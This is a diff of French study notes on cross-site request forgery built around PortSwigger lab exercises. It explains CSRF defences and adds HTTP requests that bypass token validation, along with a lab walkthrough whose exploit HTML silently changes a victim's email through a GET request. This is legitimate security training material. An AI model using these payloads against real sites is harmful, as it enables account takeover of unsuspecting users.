@@ -83,7 +83,7 @@ Aujourd'hui, détecter et exploiter un CSRF oblige souvent à contourner les dé
 - **Jeton CSRF.** Valeur unique, secrète et imprévisible, générée côté serveur et partagée avec le client. Pour une action sensible (envoi d'un formulaire, par exemple), le client doit renvoyer le bon jeton. L'attaquant a alors beaucoup de mal à fabriquer une requête valide à la place de la victime.
 - **Cookies SameSite.** Mécanisme du navigateur qui décide quand les cookies d'un site sont envoyés dans des requêtes venant d'autres sites. Comme les actions sensibles exigent en général un cookie de session authentifié, une bonne restriction SameSite empêche de les déclencher depuis un autre site. Chrome applique SameSite=Lax par défaut depuis 2021. C'est la norme proposée, donc les autres navigateurs majeurs devraient suivre.
 - **Validation du Referer.** Certaines applications vérifient l'en-tête HTTP Referer, en général pour s'assurer que la requête vient de leur propre domaine. C'est en règle générale moins efficace que le jeton CSRF.
-#### Jeton CSRF en détail
+### Jeton CSRF en détail
 Un jeton CSRF est une valeur unique, secrète et imprévisible, générée par l'application côté serveur et partagée avec le client. Pour une action sensible comme l'envoi d'un formulaire, le client doit inclure le bon jeton dans sa requête. Sinon, le serveur refuse d'exécuter l'action.
 Le moyen courant de transmettre le jeton au client est un paramètre caché dans le formulaire HTML :
 ```html
@@ -105,8 +105,24 @@ csrf=50FaWgdOhi9M9wyna8taR1k3ODOR8d6u&email=example@normal-website.com
 ```
 Bien implémenté, le jeton rend difficile la construction d'une requête valide au nom de la victime : l'attaquant ne peut pas prédire sa valeur, donc ne peut pas l'inclure dans la requête malveillante.
 Le jeton n'est pas forcément envoyé en paramètre caché d'une requête POST. Certaines applications le placent dans un en-tête HTTP, par exemple. Le mode de transmission pèse lourd sur la sécurité de l'ensemble du mécanisme.
+#### Erreurs courante dans la validation des jetons CSRF
+**La validation du jeton dépend de la méthode HTTP.** Certaines applications valident correctement le jeton sur une requête POST, mais sautent la validation sur une requête GET. L'attaquant bascule alors en GET pour contourner la protection et mener son attaque :
+```http
+GET /email/change?email=pwned@evil-user.net HTTP/1.1
+Host: vulnerable-website.com
+Cookie: session=2yQIDcpia41WrATfjPqvm9tOkDvkMvLm
+```
 
+**La validation du jeton dépend de sa présence.** Certaines applications valident le jeton quand il est présent, mais sautent la validation quand il est absent. L'attaquant supprime alors le paramètre entier qui contient le jeton, pas seulement sa valeur :
+```http
+POST /email/change HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 25
+Cookie: session=2yQIDcpia41WrATfjPqvm9tOkDvkMvLm
 
+email=pwned@evil-user.net
+```
 ## Labs PortSwigger
 - [ ] Apprentice
 - [ ] Practitioner
@@ -134,18 +150,17 @@ Pour résoudre cet exercice, utilisez votre serveur d'exploitation pour héberge
 
 Vous pouvez vous connecter à votre propre compte à l'aide des identifiants suivants : wiener:peter
 #### Solution
-1. Open Burp's browser and log in to your account. Submit the "Update email" form, and find the resulting request in your Proxy history.
-2. Send the request to Burp Repeater and observe that if you change the value of the `csrf` parameter then the request is rejected.
-3. Use "Change request method" on the context menu to convert it into a GET request and observe that the CSRF token is no longer verified.
-4. If you're using Burp Suite Professional, right-click on the request, and from the context menu select Engagement tools / Generate CSRF PoC. Enable the option to include an auto-submit script and click "Regenerate".
-    
-    Alternatively, if you're using Burp Suite Community Edition, use the following HTML template. You can get the request URL by right-clicking and selecting "Copy URL".
-    
-    `<form action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email"> <input type="hidden" name="email" value="anything@web-security-academy.net"> </form> <script> document.forms[0].submit(); </script>`
-5. Go to the exploit server, paste your exploit HTML into the "Body" section, and click "Store".
-6. To verify if the exploit will work, try it on yourself by clicking "View exploit" and checking the resulting HTTP request and response.
-7. Change the email address in your exploit so that it doesn't match your own.
-8. Store the exploit, then click "Deliver to victim" to solve the lab.
+1. Reconnaissance : récupération du formulaire `POST /my-account/change-email` (session wiener + token CSRF).
+2. Preuve de la validation en POST : POST avec `csrf=INVALID_TOKEN` → `400 "Invalid CSRF token"`. La protection est bien là.
+3. Test du bypass : `GET /my-account/change-email?email=…` sans aucun token → `302 Found`, email changé. La route accepte GET et ne valide rien en GET.
+4. Exploitation : exploit HTML déposé sur /exploit :
+`<html><body><img src="https://0a6e00f10…academy.net/my-account/change-email?email=pwned@attacker.net"></body></html>`
+5. Livraison : `formAction=DELIVER_TO_VICTIM`. Le bot victime (`user-agent Mozilla/5.0 (Victim), IP 10.0.4.234`) a chargé `/exploit`, le navigateur a émis le GET cross-site avec la session admin (cookie `SameSite=None` → envoyé), email changé côté admin.
+### Lab: CSRF where token validation depends on token being present
+This lab's email change functionality is vulnerable to CSRF.
+To solve the lab, use your exploit server to host an HTML page that uses a CSRF attack to change the viewer's email address.
+You can log in to your own account using the following credentials: `wiener:peter`
+#### Solution
 
 ## Mes notes
 - 
